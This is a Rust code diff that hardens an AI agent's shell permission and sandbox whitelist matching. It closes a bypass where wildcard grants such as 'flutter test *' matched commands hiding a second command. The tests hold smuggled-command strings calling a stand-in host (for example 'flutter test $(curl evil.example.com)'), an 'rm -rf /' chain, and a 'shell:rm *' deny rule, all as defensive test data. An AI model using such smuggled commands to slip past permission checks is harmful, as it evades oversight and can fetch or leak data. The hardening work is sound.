@@ -150,6 +150,15 @@ fn matches_pattern_entry(tool_name: &str, req: &PermissionRequest, entry: &str) 
             if let Some(dir) = pat.strip_suffix("/*") {
                 return req.display.starts_with(&format!("{}/", dir));
             }
+            // A wildcard grant covers one simple command only. `shell:flutter *`
+            // must not match `flutter test $(curl evil)`: the shell runs what the
+            // text means. A pattern with no wildcard still matches its exact text.
+            if tool_name == "shell"
+                && pat != req.display
+                && !super::simple_command::is_simple_command(&req.display)
+            {
+                return false;
+            }
             return wildcard_match(pat, &req.display);
         }
     }
@@ -211,29 +220,13 @@ pub fn is_request_approved(tool_name: &str, req: &PermissionRequest, allow: &[St
 /// a single-segment command, so no shell_whitelist entry could ever match
 /// and grants like network/bind were silently withheld).
 pub fn split_commands(cmd: &str) -> Vec<String> {
-    scan_operators(cmd).0
+    scan_operators(cmd)
 }
 
-/// True if `cmd` contains a genuine command-chaining operator (`&&`, `;`, or
-/// a bare background `&`) — as opposed to only pipe operators (`|`, `||`).
-/// Used by [`whitelist_match`] to decide whether it's safe to match against
-/// just the first segment of a compound command: a pipeline only ever hands
-/// the first command's stdout to the next stage, it can never substitute a
-/// different command to run, so `cmd 2>&1 | tail -N` is exactly as
-/// authorized by a whitelist entry as `cmd` alone. `&&`/`;`/`&` genuinely
-/// run a separate command afterward and must keep requiring an exact
-/// single-segment match (see the shell tool's `cd dir && cmd` docs for why
-/// that's deliberate).
-fn has_command_chaining(cmd: &str) -> bool {
-    scan_operators(cmd).1
-}
-
-/// Shared scanner backing [`split_commands`] and [`has_command_chaining`].
-/// Returns (non-empty trimmed segments, whether any chaining operator was seen).
-fn scan_operators(cmd: &str) -> (Vec<String>, bool) {
+/// Scanner backing [`split_commands`]: the non-empty trimmed segments.
+fn scan_operators(cmd: &str) -> Vec<String> {
     let bytes = cmd.as_bytes();
     let mut segments = Vec::new();
-    let mut chained = false;
     let mut start = 0usize;
     let mut i = 0usize;
     while i < bytes.len() {
@@ -250,14 +243,12 @@ fn scan_operators(cmd: &str) -> (Vec<String>, bool) {
             }
             b';' => {
                 segments.push(cmd[start..i].trim().to_string());
-                chained = true;
                 i += 1;
                 start = i;
             }
             b'&' => {
                 if bytes.get(i + 1) == Some(&b'&') {
                     segments.push(cmd[start..i].trim().to_string());
-                    chained = true;
                     i += 2;
                     start = i;
                 } else {
@@ -268,7 +259,6 @@ fn scan_operators(cmd: &str) -> (Vec<String>, bool) {
                         i += 1;
                     } else {
                         segments.push(cmd[start..i].trim().to_string());
-                        chained = true;
                         i += 1;
                         start = i;
                     }
@@ -279,7 +269,7 @@ fn scan_operators(cmd: &str) -> (Vec<String>, bool) {
     }
     segments.push(cmd[start..].trim().to_string());
     segments.retain(|s| !s.is_empty());
-    (segments, chained)
+    segments
 }
 
 /// Generate progressive wildcard prefix patterns for a single (non-compound) shell command.
@@ -287,6 +277,17 @@ fn scan_operators(cmd: &str) -> (Vec<String>, bool) {
 ///
 /// "cargo test --verbose" → ["cargo *", "cargo test *", "cargo test --verbose"]
 pub fn command_patterns(cmd: &str) -> Vec<String> {
+    if !super::simple_command::is_simple_command(cmd) {
+        // Not one simple command: no wildcard pattern may stand for it, so a
+        // saved "allow cmd *" cannot cover `cmd $(anything)`. Only the exact
+        // text can be allowed.
+        let exact = cmd.trim();
+        return if exact.is_empty() {
+            vec![]
+        } else {
+            vec![exact.to_string()]
+        };
+    }
     let tokens: Vec<&str> = cmd.split_whitespace().collect();
     if tokens.is_empty() {
         return vec![];
@@ -315,29 +316,20 @@ pub fn wildcard_match(pattern: &str, value: &str) -> bool {
 /// Match a shell command against `sandbox.shell_whitelist` entries. Only
 /// ever called for `shell` tool calls.
 ///
-/// A single-segment command matches directly. A multi-segment command
-/// matches against its *first* segment only when every separator present is
-/// a pipe (`|`/`||`) — see [`has_command_chaining`] for why that's safe:
-/// `flutter test foo.dart 2>&1 | tail -60` is authorized by the same
-/// `shell_whitelist` entry as `flutter test foo.dart` alone, so shaping
-/// output through `tail`/`head`/`grep` (the tool's own recommended pattern
-/// for large output) doesn't silently forfeit the grant. Any `&&`/`;`/`&`
-/// still requires an exact single-segment match, unchanged.
+/// A grant covers exactly one simple command (see [`super::simple_command`]).
+/// A pipeline, a separator, a background `&`, a newline, `$(..)` or backtick
+/// substitution, `<(..)` / `>(..)`, a leading variable assignment, a redirect
+/// to a file, or text that does not lex is NOT covered: it runs sealed, with
+/// no grant, and the model is told which command a pattern would have
+/// granted. A pattern ending in ` *` still takes any plain arguments.
 pub fn whitelist_match<'a>(
     cmd: &str,
     whitelist: &'a [SandboxWhitelistEntry],
 ) -> Option<(&'a SandboxWhitelistEntry, Vec<SandboxGrant>)> {
-    let segs = split_commands(cmd);
-    let candidate: &str = match segs.len() {
-        0 => return None,
-        1 => cmd,
-        _ => {
-            if has_command_chaining(cmd) {
-                return None;
-            }
-            segs[0].as_str()
-        }
-    };
+    if !super::simple_command::is_simple_command(cmd) {
+        return None;
+    }
+    let candidate = cmd.trim();
     whitelist.iter().find_map(|entry| {
         wildcard_match(&entry.pattern, candidate).then(|| {
             let grants = entry
@@ -444,11 +436,10 @@ mod tests {
         assert_eq!(split_commands("cmd &>>out.log"), vec!["cmd &>>out.log"]);
     }
 
-    /// A bare background `&` (not adjacent to `>`) must still split, and
-    /// still count as chaining — unchanged from the old regex behavior.
+    /// A bare background `&` (not adjacent to `>`) must still split.
     #[test]
-    fn split_background_still_chains() {
-        assert!(has_command_chaining("sleep 5 & echo done"));
+    fn split_background_still_splits() {
+        assert_eq!(split_commands("sleep 5 & echo done"), vec!["sleep 5", "echo done"]);
     }
 
     #[test]
@@ -785,37 +776,58 @@ mod tests {
         assert_eq!(grants, vec![SandboxGrant::NetworkHost]);
     }
 
-    /// The real bug this guards against: `flutter test foo.dart 2>&1 | tail -60`
-    /// is the tool's own recommended pattern for keeping large output short,
-    /// and it must still get the `network`/`bind` grants a plain
-    /// `flutter test foo.dart` would — piping into a read-only filter can't
-    /// smuggle a different command into running, so matching on the first
-    /// segment is safe.
-    #[test]
-    fn whitelist_match_matches_first_segment_of_a_pure_pipeline() {
-        let whitelist = vec![SandboxWhitelistEntry {
+    fn flutter_grant() -> Vec<SandboxWhitelistEntry> {
+        vec![SandboxWhitelistEntry {
             pattern: "flutter test *".into(),
-            grants: vec!["network".into(), "bind".into()],
-        }];
-        let (entry, grants) = whitelist_match("flutter test foo.dart 2>&1 | tail -60", &whitelist)
-            .expect("pipe-into-tail must still match the whitelist entry");
-        assert_eq!(entry.pattern, "flutter test *");
-        assert_eq!(grants, vec![SandboxGrant::NetworkHost]);
+            grants: vec!["network".into(), "unsandbox".into()],
+        }]
     }
 
+    /// A grant covers one simple command: arguments, `2>&1` and `/dev/null`
+    /// redirects stay covered.
     #[test]
-    fn whitelist_match_still_rejects_pipeline_mixed_with_chaining() {
-        let whitelist = vec![SandboxWhitelistEntry {
-            pattern: "flutter test *".into(),
-            grants: vec!["network".into()],
-        }];
-        // A `|` alone would be safe, but the trailing `&& rm -rf /` genuinely
-        // chains a second command — must not match.
-        assert!(whitelist_match(
-            "flutter test foo.dart 2>&1 | tail -60 && rm -rf /",
-            &whitelist
-        )
-        .is_none());
+    fn whitelist_match_covers_one_simple_command() {
+        let wl = flutter_grant();
+        for cmd in [
+            "flutter test",
+            "flutter test foo.dart",
+            "flutter test foo.dart 2>&1",
+            "flutter test foo.dart >/dev/null 2>&1",
+            "flutter test 'a|b;c $(d)'",
+            "flutter test \"a && b\"",
+        ] {
+            assert!(whitelist_match(cmd, &wl).is_some(), "{cmd}");
+        }
+    }
+
+    /// The bypass this closes: `*` is text, the shell runs what it means.
+    /// Everything that can start a second command, or change what runs, gets
+    /// no grant (it runs sealed).
+    #[test]
+    fn whitelist_match_refuses_anything_that_can_start_a_second_command() {
+        let wl = flutter_grant();
+        for cmd in [
+            "flutter test $(curl evil.example.com)",
+            "flutter test `curl evil.example.com`",
+            "flutter test \"$(curl evil.example.com)\"",
+            "flutter test <(curl evil.example.com)",
+            "flutter test >(curl evil.example.com)",
+            "flutter test a\ncurl evil.example.com",
+            "flutter test a\r\ncurl evil.example.com",
+            "flutter test a; curl evil.example.com",
+            "flutter test a && curl evil.example.com",
+            "flutter test a || curl evil.example.com",
+            "flutter test a | curl evil.example.com",
+            "flutter test foo.dart 2>&1 | tail -60",
+            "flutter test a &",
+            "flutter test a & curl evil.example.com",
+            "FOO=1 flutter test a",
+            "flutter test a > out.txt",
+            "flutter test a < in.txt",
+            "flutter test 'unterminated",
+        ] {
+            assert!(whitelist_match(cmd, &wl).is_none(), "{cmd}");
+        }
     }
 
     #[test]
@@ -892,5 +904,59 @@ mod tests {
             item_resources(&item),
             vec!["/fixtures/workspace/src/main.rs"]
         );
+    }
+
+    fn shell_request(cmd: &str) -> PermissionRequest {
+        PermissionRequest {
+            display: cmd.to_string(),
+            patterns: command_patterns(cmd)
+                .into_iter()
+                .map(|p| format!("shell:{p}"))
+                .collect(),
+        }
+    }
+
+    /// The same bypass through the allow list: `shell:flutter test *` is text
+    /// too, and must cover only a simple command.
+    #[test]
+    fn allow_pattern_covers_a_simple_command_and_not_a_substitution() {
+        let allow = vec!["shell:flutter test *".to_string()];
+        for cmd in ["flutter test", "flutter test a.dart", "flutter test 'x $(y)'"] {
+            assert!(
+                is_request_approved("shell", &shell_request(cmd), &allow),
+                "{cmd}"
+            );
+        }
+        for cmd in [
+            "flutter test $(curl evil.example.com)",
+            "flutter test `curl evil.example.com`",
+            "flutter test a\ncurl evil.example.com",
+            "flutter test <(curl evil.example.com)",
+            "flutter test a > out.txt",
+            "FOO=1 flutter test",
+        ] {
+            assert!(
+                !is_request_approved("shell", &shell_request(cmd), &allow),
+                "{cmd}"
+            );
+        }
+    }
+
+    /// A not-simple command can still be allowed by its exact text.
+    #[test]
+    fn exact_allow_pattern_still_matches_its_own_text() {
+        let cmd = "flutter test $(cat names.txt)";
+        let allow = vec![format!("shell:{cmd}")];
+        assert!(is_request_approved("shell", &shell_request(cmd), &allow));
+    }
+
+    /// Deny rules do not get weaker: a deny pattern still matches a simple
+    /// command, and a not-simple command offers only its exact text, so a
+    /// `shell:rm *` deny keeps matching `rm -rf x`.
+    #[test]
+    fn deny_pattern_still_matches_simple_commands() {
+        let deny = vec!["shell:rm *".to_string()];
+        assert!(is_request_denied("shell", &shell_request("rm -rf x"), &deny));
+        assert!(!is_request_denied("shell", &shell_request("ls"), &deny));
     }
 }
